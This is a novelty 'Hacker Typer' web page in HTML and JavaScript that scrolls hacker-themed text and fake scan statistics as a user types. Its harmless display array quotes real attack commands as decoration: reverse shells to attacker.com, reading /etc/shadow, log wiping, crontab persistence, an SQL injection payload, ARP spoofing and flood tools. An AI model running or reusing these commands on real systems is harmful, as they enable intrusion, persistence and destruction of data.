@@ -1,0 +1,848 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Hacker Typer</title>
+    <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><rect width='100' height='100' fill='%23000'/><text y='75' x='50' text-anchor='middle' font-size='70' font-family='monospace' fill='%230f0'>_</text></svg>">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+
+        body {
+            background: #0a0a0a;
+            color: #00ff41;
+            font-family: 'Courier New', 'Consolas', monospace;
+            overflow: hidden;
+            height: 100vh;
+            cursor: none;
+            user-select: none;
+        }
+
+        /* CRT scanline effect */
+        body::after {
+            content: '';
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: repeating-linear-gradient(
+                0deg,
+                rgba(0, 0, 0, 0.15),
+                rgba(0, 0, 0, 0.15) 1px,
+                transparent 1px,
+                transparent 2px
+            );
+            pointer-events: none;
+            z-index: 1000;
+        }
+
+        /* CRT flicker */
+        body::before {
+            content: '';
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 255, 65, 0.03);
+            pointer-events: none;
+            z-index: 999;
+            animation: flicker 0.1s infinite;
+        }
+
+        @keyframes flicker {
+            0%, 100% { opacity: 0.97; }
+            50% { opacity: 1; }
+        }
+
+        /* Vignette */
+        #vignette {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: radial-gradient(ellipse at center, transparent 60%, rgba(0,0,0,0.7) 100%);
+            pointer-events: none;
+            z-index: 998;
+        }
+
+        /* Header bar */
+        #header {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            padding: 8px 16px;
+            background: rgba(0, 20, 0, 0.9);
+            border-bottom: 1px solid #00ff41;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            z-index: 100;
+            font-size: 0.85rem;
+        }
+
+        #header .title {
+            color: #00ff41;
+            text-shadow: 0 0 10px #00ff41;
+        }
+
+        #header .status {
+            color: #00aa2a;
+        }
+
+        #header .blink {
+            animation: blink 1s step-end infinite;
+        }
+
+        @keyframes blink {
+            50% { opacity: 0; }
+        }
+
+        /* Main code area */
+        #code-area {
+            position: fixed;
+            top: 40px;
+            left: 0;
+            width: 100%;
+            height: calc(100vh - 40px);
+            padding: 16px;
+            overflow: hidden;
+            font-size: 0.8rem;
+            line-height: 1.4;
+            white-space: pre-wrap;
+            word-break: break-all;
+        }
+
+        #code-area .line {
+            opacity: 0;
+            animation: fadeIn 0.1s forwards;
+        }
+
+        @keyframes fadeIn {
+            to { opacity: 1; }
+        }
+
+        /* Color classes */
+        .green { color: #00ff41; }
+        .dim { color: #007a1e; }
+        .bright { color: #55ff77; text-shadow: 0 0 5px #00ff41; }
+        .yellow { color: #ffff00; }
+        .red { color: #ff0040; }
+        .cyan { color: #00ffff; }
+        .white { color: #cccccc; }
+        .purple { color: #cc00ff; }
+
+        /* Side panel */
+        #side-panel {
+            position: fixed;
+            right: 0;
+            top: 40px;
+            width: 220px;
+            height: calc(100vh - 40px);
+            background: rgba(0, 10, 0, 0.85);
+            border-left: 1px solid #003300;
+            padding: 12px;
+            font-size: 0.7rem;
+            z-index: 50;
+            overflow: hidden;
+        }
+
+        #side-panel .section {
+            margin-bottom: 16px;
+            padding-bottom: 8px;
+            border-bottom: 1px solid #003300;
+        }
+
+        #side-panel .section-title {
+            color: #00aa2a;
+            margin-bottom: 6px;
+            font-weight: bold;
+        }
+
+        #side-panel .bar {
+            height: 8px;
+            background: #001a00;
+            margin: 4px 0;
+            border: 1px solid #003300;
+            position: relative;
+            overflow: hidden;
+        }
+
+        #side-panel .bar-fill {
+            height: 100%;
+            background: #00ff41;
+            transition: width 0.3s;
+            box-shadow: 0 0 6px #00ff41;
+        }
+
+        #side-panel .stat-row {
+            display: flex;
+            justify-content: space-between;
+            margin: 3px 0;
+            color: #007a1e;
+        }
+
+        #side-panel .stat-val {
+            color: #00ff41;
+        }
+
+        /* IP tracking */
+        #ip-log {
+            max-height: 120px;
+            overflow: hidden;
+        }
+
+        #ip-log .ip-entry {
+            color: #005500;
+            font-size: 0.65rem;
+            animation: slideIn 0.3s;
+        }
+
+        @keyframes slideIn {
+            from { transform: translateX(20px); opacity: 0; }
+            to { transform: translateX(0); opacity: 1; }
+        }
+
+        /* Bottom bar */
+        #bottom-bar {
+            position: fixed;
+            bottom: 0;
+            left: 0;
+            width: calc(100% - 220px);
+            padding: 6px 16px;
+            background: rgba(0, 20, 0, 0.9);
+            border-top: 1px solid #003300;
+            display: flex;
+            justify-content: space-between;
+            font-size: 0.75rem;
+            color: #007a1e;
+            z-index: 100;
+        }
+
+        #bottom-bar .keys {
+            color: #00aa2a;
+        }
+
+        /* Boot screen */
+        #boot-screen {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #000;
+            z-index: 2000;
+            padding: 40px;
+            font-size: 0.9rem;
+            line-height: 1.6;
+        }
+
+        #boot-screen .boot-line {
+            opacity: 0;
+            animation: bootLine 0.05s forwards;
+        }
+
+        @keyframes bootLine {
+            to { opacity: 1; }
+        }
+
+        #boot-screen .cursor {
+            display: inline-block;
+            width: 10px;
+            height: 18px;
+            background: #00ff41;
+            animation: blink 0.7s step-end infinite;
+            vertical-align: middle;
+        }
+
+        /* Glitch effect on space */
+        .glitch-active {
+            animation: glitch 0.15s;
+        }
+
+        @keyframes glitch {
+            0% { transform: translate(0); filter: hue-rotate(0deg); }
+            25% { transform: translate(-3px, 2px); filter: hue-rotate(90deg); }
+            50% { transform: translate(3px, -2px); filter: hue-rotate(180deg); }
+            75% { transform: translate(-2px, -1px); filter: hue-rotate(270deg); }
+            100% { transform: translate(0); filter: hue-rotate(360deg); }
+        }
+
+        /* Covert mode - makes it look like a normal terminal */
+        #covert-bar {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            padding: 4px 8px;
+            background: #1a1a1a;
+            color: #aaa;
+            font-size: 0.75rem;
+            z-index: 1001;
+        }
+
+        body.covert #header,
+        body.covert #side-panel,
+        body.covert #bottom-bar,
+        body.covert #code-area {
+            display: none;
+        }
+
+        body.covert #covert-bar {
+            display: block;
+        }
+
+        body.covert #covert-content {
+            display: block;
+        }
+
+        #covert-content {
+            display: none;
+            position: fixed;
+            top: 28px;
+            left: 0;
+            width: 100%;
+            height: calc(100vh - 28px);
+            padding: 16px;
+            color: #aaa;
+            font-size: 0.85rem;
+            line-height: 1.6;
+        }
+    </style>
+</head>
+<body>
+
+    <div id="vignette"></div>
+
+    <!-- Boot screen -->
+    <div id="boot-screen"></div>
+
+    <!-- Covert mode bar -->
+    <div id="covert-bar">user@localhost:~$ <span id="covert-typing"></span><span class="cursor" style="background:#aaa;height:14px;"></span></div>
+    <div id="covert-content"></div>
+
+    <!-- Header -->
+    <div id="header">
+        <span class="title">SECURE TERMINAL v4.2.1</span>
+        <span class="status">
+            <span id="connection-status">ENCRYPTED</span> | 
+            <span id="uptime">00:00:00</span> | 
+            <span class="blink">●</span> LIVE
+        </span>
+    </div>
+
+    <!-- Code area -->
+    <div id="code-area"></div>
+
+    <!-- Side panel -->
+    <div id="side-panel">
+        <div class="section">
+            <div class="section-title">NETWORK SCAN</div>
+            <div class="stat-row"><span>Targets</span><span class="stat-val" id="targets">0</span></div>
+            <div class="stat-row"><span>Vulnerable</span><span class="stat-val" id="vulnerable">0</span></div>
+            <div class="stat-row"><span>Firewalls</span><span class="stat-val" id="firewalls">0</span></div>
+            <div class="bar"><div class="bar-fill" id="scan-bar" style="width: 0%"></div></div>
+        </div>
+        <div class="section">
+            <div class="section-title">DECRYPTION</div>
+            <div class="stat-row"><span>AES-256</span><span class="stat-val" id="aes">0%</span></div>
+            <div class="bar"><div class="bar-fill" id="aes-bar" style="width: 0%"></div></div>
+            <div class="stat-row"><span>RSA-4096</span><span class="stat-val" id="rsa">0%</span></div>
+            <div class="bar"><div class="bar-fill" id="rsa-bar" style="width: 0%; background: #ffff00;"></div></div>
+        </div>
+        <div class="section">
+            <div class="section-title">BREACH STATUS</div>
+            <div class="stat-row"><span>Port</span><span class="stat-val" id="port">--</span></div>
+            <div class="stat-row"><span>Access</span><span class="stat-val" id="access">NONE</span></div>
+            <div class="stat-row"><span>Privilege</span><span class="stat-val" id="priv">USER</span></div>
+        </div>
+        <div class="section">
+            <div class="section-title">IP LOG</div>
+            <div id="ip-log"></div>
+        </div>
+    </div>
+
+    <!-- Bottom bar -->
+    <div id="bottom-bar">
+        <span class="keys">ANY KEY = TYPE | SPACE = GLITCH | C = COVERT MODE | ESC = CLEAR</span>
+        <span id="char-count">0 chars</span>
+    </div>
+
+    <script>
+        // ═══════════════════════════════════
+        // HACKER CODE DATABASE
+        // ═══════════════════════════════════
+        const codeSnippets = [
+            { text: "import socket, threading, struct", cls: "purple" },
+            { text: "from Crypto.Cipher import AES", cls: "purple" },
+            { text: "import paramiko, os, sys, time", cls: "purple" },
+            { text: "", cls: "" },
+            { text: "def exploit(target, port=443):", cls: "cyan" },
+            { text: "    sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)", cls: "green" },
+            { text: "    sock.settimeout(5)", cls: "green" },
+            { text: "    try:", cls: "green" },
+            { text: "        sock.connect((target, port))", cls: "bright" },
+            { text: "        print(f'[+] Connected to {target}:{port}')", cls: "green" },
+            { text: "    except socket.error as e:", cls: "red" },
+            { text: "        print(f'[-] Connection failed: {e}')", cls: "red" },
+            { text: "        return False", cls: "red" },
+            { text: "", cls: "" },
+            { text: "# Scanning for open ports...", cls: "dim" },
+            { text: "for port in range(1, 65535):", cls: "green" },
+            { text: "    result = sock.connect_ex((target, port))", cls: "green" },
+            { text: "    if result == 0:", cls: "bright" },
+            { text: "        print(f'[!] Port {port} is OPEN')", cls: "yellow" },
+            { text: "        open_ports.append(port)", cls: "green" },
+            { text: "", cls: "" },
+            { text: "# Attempting SQL injection...", cls: "dim" },
+            { text: "payload = \"' OR 1=1--\"", cls: "yellow" },
+            { text: "query = f\"SELECT * FROM users WHERE id={payload}\"", cls: "green" },
+            { text: "cursor.execute(query)", cls: "green" },
+            { text: "if cursor.rowcount > 0:", cls: "bright" },
+            { text: "    print('[+] SQL Injection successful!')", cls: "yellow" },
+            { text: "", cls: "" },
+            { text: "# Brute forcing admin password...", cls: "dim" },
+            { text: "wordlist = ['admin', 'password', '123456', 'root']", cls: "green" },
+            { text: "for word in wordlist:", cls: "green" },
+            { text: "    hash = hashlib.md5(word.encode()).hexdigest()", cls: "green" },
+            { text: "    if hash == target_hash:", cls: "bright" },
+            { text: "        print(f'[+] Password found: {word}')", cls: "yellow" },
+            { text: "        break", cls: "green" },
+            { text: "", cls: "" },
+            { text: "# Bypassing firewall rules...", cls: "dim" },
+            { text: "iptables -A INPUT -p tcp --dport 80 -j ACCEPT", cls: "cyan" },
+            { text: "iptables -A INPUT -p tcp --dport 443 -j ACCEPT", cls: "cyan" },
+            { text: "iptables -A INPUT -j DROP", cls: "red" },
+            { text: "echo '[+] Firewall configured'", cls: "green" },
+            { text: "", cls: "" },
+            { text: "# Extracting sensitive data...", cls: "dim" },
+            { text: "SELECT username, password, email FROM accounts;", cls: "yellow" },
+            { text: "Dumping table 'users'...", cls: "green" },
+            { text: "Dumping table 'credit_cards'...", cls: "green" },
+            { text: "Dumping table 'ssn'...", cls: "bright" },
+            { text: "[+] 1,247 records extracted", cls: "yellow" },
+            { text: "", cls: "" },
+            { text: "# Establishing reverse shell...", cls: "dim" },
+            { text: "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1", cls: "red" },
+            { text: "nc -e /bin/sh attacker.com 4444", cls: "red" },
+            { text: "python -c 'import pty;pty.spawn(\"/bin/bash\")'", cls: "red" },
+            { text: "[+] Shell access obtained", cls: "bright" },
+            { text: "", cls: "" },
+            { text: "# Privilege escalation...", cls: "dim" },
+            { text: "sudo -l", cls: "green" },
+            { text: "find / -perm -u=s -type f 2>/dev/null", cls: "green" },
+            { text: "cat /etc/shadow", cls: "yellow" },
+            { text: "chmod +s /bin/bash", cls: "bright" },
+            { text: "[+] Root access achieved", cls: "yellow" },
+            { text: "", cls: "" },
+            { text: "# Covering tracks...", cls: "dim" },
+            { text: "rm -rf /var/log/*", cls: "red" },
+            { text: "history -c", cls: "red" },
+            { text: "echo '0 0 * * * root /tmp/.hidden' >> /etc/crontab", cls: "cyan" },
+            { text: "[+] Logs cleared", cls: "green" },
+            { text: "", cls: "" },
+            { text: "# Decrypting files...", cls: "dim" },
+            { text: "openssl enc -d -aes-256-cbc -in secret.enc -out secret.txt", cls: "green" },
+            { text: "gpg --decrypt --passphrase 'hunter2' secret.gpg", cls: "green" },
+            { text: "TrueCrypt --mount --password=*** X: /mnt/decrypt", cls: "green" },
+            { text: "[+] Decryption complete", cls: "bright" },
+            { text: "", cls: "" },
+            { text: "# Packet capture analysis...", cls: "dim" },
+            { text: "tcpdump -i eth0 -w capture.pcap -c 1000", cls: "cyan" },
+            { text: "tshark -r capture.pcap -Y 'http.request'", cls: "cyan" },
+            { text: "Wireshark: following TCP stream...", cls: "green" },
+            { text: "[+] Captured 847 packets", cls: "yellow" },
+            { text: "", cls: "" },
+            { text: "# Exploiting buffer overflow...", cls: "dim" },
+            { text: "buffer = 'A' * 1024 + '\\x90' * 64 + shellcode", cls: "yellow" },
+            { text: "payload = struct.pack('<I', 0x7C86F23B) + buffer", cls: "yellow" },
+            { text: "sock.send(payload)", cls: "green" },
+            { text: "[+] EIP overwritten successfully", cls: "bright" },
+            { text: "", cls: "" },
+            { text: "# MITM attack initiated...", cls: "dim" },
+            { text: "arpspoof -i eth0 -t 192.168.1.1 192.168.1.100", cls: "red" },
+            { text: "ettercap -T -M arp /192.168.1.1/ /192.168.1.100/", cls: "red" },
+            { text: "driftnet -i eth0 -p", cls: "red" },
+            { text: "[+] Traffic intercepted", cls: "yellow" },
+            { text: "", cls: "" },
+            { text: "# DNS poisoning...", cls: "dim" },
+            { text: "ettercap -T -P dns_spoof -M arp /192.168.1.1/", cls: "red" },
+            { text: "echo '192.168.1.1 evil.com' >> /etc/hosts", cls: "red" },
+            { text: "[+] DNS cache poisoned", cls: "yellow" },
+            { text: "", cls: "" },
+            { text: "# Session hijacking...", cls: "dim" },
+            { text: "hijack -t 192.168.1.100 -s 192.168.1.1 -p 80", cls: "red" },
+            { text: "cookie = 'session_id=admin_bypass'", cls: "yellow" },
+            { text: "[+] Session hijacked", cls: "bright" },
+            { text: "", cls: "" },
+            { text: "# Keylogger active...", cls: "dim" },
+            { text: "while True:", cls: "green" },
+            { text: "    key = keyboard.read_key()", cls: "green" },
+            { text: "    log.write(f'{datetime.now()}: {key}\\n')", cls: "green" },
+            { text: "    if key == 'password':", cls: "yellow" },
+            { text: "        send_to_server(key)", cls: "red" },
+            { text: "[+] Keylogger deployed", cls: "bright" },
+            { text: "", cls: "" },
+            { text: "# Worm propagation...", cls: "dim" },
+            { text: "for host in subnet:", cls: "red" },
+            { text: "    if ssh_bruteforce(host, wordlist):", cls: "red" },
+            { text: "        scp worm.sh host:/tmp/", cls: "red" },
+            { text: "        ssh host 'chmod +x /tmp/worm.sh && /tmp/worm.sh'", cls: "red" },
+            { text: "[+] Worm spreading...", cls: "yellow" },
+            { text: "", cls: "" },
+            { text: "# Cryptominer deployed...", cls: "dim" },
+            { text: "xmrig -o pool.minexmr.com:4444 -u wallet_address", cls: "cyan" },
+            { text: "[+] Hashrate: 12.7 MH/s", cls: "green" },
+            { text: "", cls: "" },
+            { text: "# Ransomware encrypting...", cls: "dim" },
+            { text: "for file in glob.glob('**/*', recursive=True):", cls: "red" },
+            { text: "    encrypt_aes256(file, key)", cls: "red" },
+            { text: "    os.rename(file, file + '.locked')", cls: "red" },
+            { text: "[+] 847 files encrypted", cls: "yellow" },
+            { text: "[+] Send 0.5 BTC to unlock", cls: "bright" },
+            { text: "", cls: "" },
+            { text: "# DDoS attack launched...", cls: "dim" },
+            { text: "hping3 -S --flood -p 80 target.com", cls: "red" },
+            { text: "slowloris.py -s 500 target.com", cls: "red" },
+            { text: "loic.exe /target target.com /port 80 /method TCP", cls: "red" },
+            { text: "[+] Sending 50,000 packets/sec...", cls: "yellow" },
+            { text: "", cls: "" },
+            { text: "# Zero-day exploit loaded...", cls: "dim" },
+            { text: "CVE-2024-0001: Buffer overflow in kernel mode", cls: "red" },
+            { text: "Payload: shellcode_encoder.py --format x64", cls: "yellow" },
+            { text: "ROP chain constructed successfully", cls: "bright" },
+            { text: "[+] Exploit ready for deployment", cls: "yellow" },
+            { text: "", cls: "" },
+            { text: "# Social engineering...", cls: "dim" },
+            { text: "phishing_email.send(to='employees@target.com')", cls: "cyan" },
+            { text: "template = 'URGENT: Password expires in 24h'", cls: "cyan" },
+            { text: "click_rate = 67.3%", cls: "yellow" },
+            { text: "[+] 34 credentials harvested", cls: "bright" },
+            { text: "", cls: "" },
+            { text: "# Airplane mode engaged", cls: "dim" },
+            { text: "rfkill block wifi", cls: "cyan" },
+            { text: "macchanger -r wlan0", cls: "cyan" },
+            { text: "[+] MAC address randomized", cls: "green" },
+            { text: "", cls: "" },
+            { text: "# Tor circuit established", cls: "dim" },
+            { text: "tor --SocksPort 9050 --ControlPort 9051", cls: "cyan" },
+            { text: "proxychains nmap -sT -Pn target.com", cls: "cyan" },
+            { text: "[+] IP: 185.220.101.47 (Netherlands)", cls: "green" },
+            { text: "", cls: "" },
+            { text: "# GPS spoofing...", cls: "dim" },
+            { text: "gps-sdr-sim -b 8 -e ephemeris.bin -o gps.bin", cls: "cyan" },
+            { text: "hackrf_transfer -f 1575420000 -s 2600000 -t gps.bin", cls: "cyan" },
+            { text: "[+] Location spoofed to Area 51", cls: "yellow" },
+            { text: "", cls: "" },
+            { text: "# Deep web crawler...", cls: "dim" },
+            { text: "onion_crawler.py --depth 5 --threads 50", cls: "purple" },
+            { text: "found: 23 hidden services", cls: "yellow" },
+            { text: "found: 7 marketplaces", cls: "yellow" },
+            { text: "found: 1 forum (invite only)", cls: "bright" },
+            { text: "", cls: "" },
+            { text: "# Satellite uplink...", cls: "dim" },
+            { text: "iridium_modem --connect --satellite 114", cls: "cyan" },
+            { text: "[+] Connected to Iridium constellation", cls: "green" },
+            { text: "bandwidth: 2.4 kbps (secure)", cls: "dim" },
+            { text: "", cls: "" },
+            { text: "# Drone feed intercepted...", cls: "dim" },
+            { text: "drone-hijack --freq 2.4GHz --override", cls: "red" },
+            { text: "[+] Feed: MQ-9 Reaper | Alt: 30,000ft", cls: "yellow" },
+            { text: "[+] Taking screenshot...", cls: "bright" },
+            { text: "", cls: "" },
+            { text: "# Nuclear codes accessed...", cls: "dim" },
+            { text: "CHEYENNE_MOUNTAIN: AUTHORIZED", cls: "red" },
+            { text: "DEFCON level: 3", cls: "red" },
+            { text: "[+] Wait this is just a simulation right?", cls: "yellow" },
+            { text: "", cls: "" },
+            { text: "# Time travel initiated...", cls: "dim" },
+            { text: "flux_capacitor.charge(1.21 gigawatts)", cls: "purple" },
+            { text: "target_date = '1985-10-26 01:21:00'", cls: "purple" },
+            { text: "[+] Temporal displacement in progress...", cls: "bright" },
+            { text: "", cls: "" },
+            { text: "# Reality glitch detected...", cls: "dim" },
+            { text: "ERROR: The matrix is leaking", cls: "red" },
+            { text: "WARNING: NPCs becoming self-aware", cls: "red" },
+            { text: "[+] There is no spoon", cls: "purple" },
+            { text: "", cls: "" },
+            { text: "# Bitcoin mining at max capacity...", cls: "dim" },
+            { text: "hashrate: 847 TH/s", cls: "green" },
+            { text: "power draw: 15 MW", cls: "yellow" },
+            { text: "[+] Mining from the sun", cls: "bright" },
+        ];
+
+        // Fake IPs for the log
+        const fakeIPs = [
+            "192.168.1.", "10.0.0.", "172.16.0.", "8.8.8.", "1.1.1.",
+            "185.220.101.", "198.51.100.", "203.0.113.", "192.0.2."
+        ];
+
+        const cities = [
+            "Moscow", "Beijing", "London", "Berlin", "Tokyo",
+            "Sao Paulo", "Sydney", "Mumbai", "Cairo", "Lagos",
+            "Amsterdam", "Paris", "Toronto", "Seoul", "Istanbul"
+        ];
+
+        // ═══════════════════════════════════
+        // GAME STATE
+        // ═══════════════════════════════════
+        let charCount = 0;
+        let covertMode = false;
+        let startTime = Date.now();
+        let codeIndex = 0;
+
+        const codeArea = document.getElementById('code-area');
+        const charCountEl = document.getElementById('char-count');
+        const bootScreen = document.getElementById('boot-screen');
+
+        // ═══════════════════════════════════
+        // BOOT SEQUENCE
+        // ═══════════════════════════════════
+        const bootLines = [
+            "BIOS v2.4.1 - Initializing...",
+            "CPU: AMD Ryzen 9 7950X3D @ 4.5GHz",
+            "RAM: 32GB DDR5-6000",
+            "GPU: NVIDIA RTX 5090",
+            "Storage: Samsung 990 PRO 2TB",
+            "",
+            "Loading Secure Terminal v4.2.1...",
+            "[OK] Kernel modules loaded",
+            "[OK] Network interfaces up",
+            "[OK] Encryption engines ready",
+            "[OK] VPN tunnel established",
+            "[OK] Tor circuit connected",
+            "[OK] Firewall bypassed",
+            "[OK] IDS evasion active",
+            "[OK] Payload delivered",
+            "",
+            "SYSTEM READY",
+            "",
+            "Press ANY KEY to begin...",
+        ];
+
+        async function bootSequence() {
+            for (let i = 0; i < bootLines.length; i++) {
+                const line = document.createElement('div');
+                line.className = 'boot-line';
+                line.textContent = bootLines[i];
+                line.style.animationDelay = `${i * 80}ms`;
+                bootScreen.appendChild(line);
+                await sleep(80);
+            }
+            // Wait for keypress
+            await new Promise(resolve => {
+                const handler = () => {
+                    document.removeEventListener('keydown', handler);
+                    resolve();
+                };
+                document.addEventListener('keydown', handler);
+                document.addEventListener('click', handler);
+            });
+            // Fade out boot screen
+            bootScreen.style.transition = 'opacity 0.5s';
+            bootScreen.style.opacity = '0';
+            setTimeout(() => bootScreen.remove(), 500);
+        }
+
+        function sleep(ms) {
+            return new Promise(r => setTimeout(r, ms));
+        }
+
+        // ═══════════════════════════════════
+        // TYPE CODE
+        // ═══════════════════════════════════
+        function typeNextLine() {
+            const snippet = codeSnippets[codeIndex % codeSnippets.length];
+            codeIndex++;
+
+            const line = document.createElement('div');
+            line.className = `line ${snippet.cls}`;
+            line.textContent = snippet.text;
+            codeArea.appendChild(line);
+
+            // Auto-scroll: remove old lines if too many
+            while (codeArea.children.length > 150) {
+                codeArea.removeChild(codeArea.firstChild);
+            }
+
+            charCount += snippet.text.length;
+            charCountEl.textContent = `${charCount.toLocaleString()} chars`;
+
+            // Scroll to bottom
+            codeArea.scrollTop = codeArea.scrollHeight;
+        }
+
+        function typeMultiple(n) {
+            for (let i = 0; i < n; i++) {
+                setTimeout(typeNextLine, i * 30);
+            }
+        }
+
+        // ═══════════════════════════════════
+        // SIDE PANEL UPDATES
+        // ═══════════════════════════════════
+        let targets = 0, vulnerable = 0, firewalls = 0;
+        let aesProgress = 0, rsaProgress = 0;
+        let currentPort = 0, accessLevel = 0;
+
+        const accessLevels = ['NONE', 'READ', 'WRITE', 'ADMIN', 'ROOT', 'GOD'];
+        const privLevels = ['USER', 'SERVICE', 'ADMIN', 'SYSTEM', 'KERNEL', 'RING0'];
+
+        function updateSidePanel() {
+            // Network scan
+            targets += Math.floor(Math.random() * 3);
+            vulnerable += Math.random() < 0.3 ? 1 : 0;
+            firewalls += Math.random() < 0.15 ? 1 : 0;
+            document.getElementById('targets').textContent = targets;
+            document.getElementById('vulnerable').textContent = vulnerable;
+            document.getElementById('firewalls').textContent = firewalls;
+            document.getElementById('scan-bar').style.width = `${Math.min(100, (targets / 100) * 100)}%`;
+
+            // Decryption
+            aesProgress = Math.min(100, aesProgress + Math.random() * 5);
+            rsaProgress = Math.min(100, rsaProgress + Math.random() * 3);
+            document.getElementById('aes').textContent = `${Math.floor(aesProgress)}%`;
+            document.getElementById('aes-bar').style.width = `${aesProgress}%`;
+            document.getElementById('rsa').textContent = `${Math.floor(rsaProgress)}%`;
+            document.getElementById('rsa-bar').style.width = `${rsaProgress}%`;
+
+            // Breach
+            if (Math.random() < 0.1) {
+                currentPort = Math.floor(Math.random() * 65535) + 1;
+                document.getElementById('port').textContent = currentPort;
+            }
+            if (Math.random() < 0.05) {
+                accessLevel = Math.min(5, accessLevel + 1);
+                document.getElementById('access').textContent = accessLevels[accessLevel];
+                document.getElementById('access').style.color = accessLevel >= 3 ? '#ff0040' : '#00ff41';
+            }
+            if (Math.random() < 0.03) {
+                document.getElementById('priv').textContent = privLevels[Math.min(5, Math.floor(Math.random() * 6))];
+                document.getElementById('priv').style.color = '#ffff00';
+            }
+
+            // IP log
+            if (Math.random() < 0.4) {
+                addIPLog();
+            }
+        }
+
+        function addIPLog() {
+            const log = document.getElementById('ip-log');
+            const ip = fakeIPs[Math.floor(Math.random() * fakeIPs.length)] + Math.floor(Math.random() * 255);
+            const city = cities[Math.floor(Math.random() * cities.length)];
+            const entry = document.createElement('div');
+            entry.className = 'ip-entry';
+            entry.textContent = `${ip} (${city})`;
+            log.insertBefore(entry, log.firstChild);
+            while (log.children.length > 8) {
+                log.removeChild(log.lastChild);
+            }
+        }
+
+        // Uptime
+        function updateUptime() {
+            const elapsed = Math.floor((Date.now() - startTime) / 1000);
+            const h = String(Math.floor(elapsed / 3600)).padStart(2, '0');
+            const m = String(Math.floor((elapsed % 3600) / 60)).padStart(2, '0');
+            const s = String(elapsed % 60).padStart(2, '0');
+            document.getElementById('uptime').textContent = `${h}:${m}:${s}`;
+        }
+
+        setInterval(updateUptime, 1000);
+        setInterval(updateSidePanel, 500);
+
+        // ═══════════════════════════════════
+        // INPUT HANDLING
+        // ═══════════════════════════════════
+        document.addEventListener('keydown', (e) => {
+            // Skip if boot screen is active
+            if (bootScreen.parentNode) return;
+
+            // Covert mode toggle
+            if (e.key === 'c' || e.key === 'C') {
+                covertMode = !covertMode;
+                document.body.classList.toggle('covert', covertMode);
+                if (covertMode) {
+                    startCovertMode();
+                }
+                return;
+            }
+
+            // Clear
+            if (e.key === 'Escape') {
+                codeArea.innerHTML = '';
+                charCount = 0;
+                charCountEl.textContent = '0 chars';
+                return;
+            }
+
+            // Glitch on space
+            if (e.key === ' ') {
+                e.preventDefault();
+                document.body.classList.add('glitch-active');
+                setTimeout(() => document.body.classList.remove('glitch-active'), 150);
+                typeMultiple(10);
+                return;
+            }
+
+            // Any other key types code
+            typeMultiple(Math.floor(Math.random() * 3) + 1);
+        });
+
+        // Also trigger on click
+        document.addEventListener('click', () => {
+            if (bootScreen.parentNode) return;
+            typeMultiple(Math.floor(Math.random() * 3) + 1);
+        });
+
+        // ═══════════════════════════════════
+        // COVERT MODE
+        // ═══════════════════════════════════
+        let covertInterval = null;
+
+        function startCovertMode() {
+            if (covertInterval) clearInterval(covertInterval);
+            const typingEl = document.getElementById('covert-typing');
+            const contentEl = document.getElementById('covert-content');
+            const commands = [
+                'ls -la',
+                'cat /etc/passwd',
+                'grep -r "password" .',
+                'netstat -an',
+                'ps aux | grep python',
+                'df -h',
+                'top -bn1',
+                'find / -name "*.log" 2>/dev/null',
+                'tail -f /var/log/syslog',
+                'wget http://internal-server/backup.zip',
+            ];
+            let cmdIndex = 0;
+
+            covertInterval = setInterval(() => {
+                const cmd = commands[cmdIndex % commands.length];
+                cmdIndex++;
+                typingEl.textContent = cmd;
+            }, 2000);
+        }
+
+        // ═══════════════════════════════════
+        // AUTO-TYPE ON IDLE (makes it look active)
+        // ═══════════════════════════════════
+        setInterval(() => {
+            if (!bootScreen.parentNode && !covertMode) {
+                typeNextLine();
+            }
+        }, 2000);
+
+        // ═══════════════════════════════════
+        // START
+        // ═══════════════════════════════════
+        bootSequence();
+    </script>
+</body>
+</html>
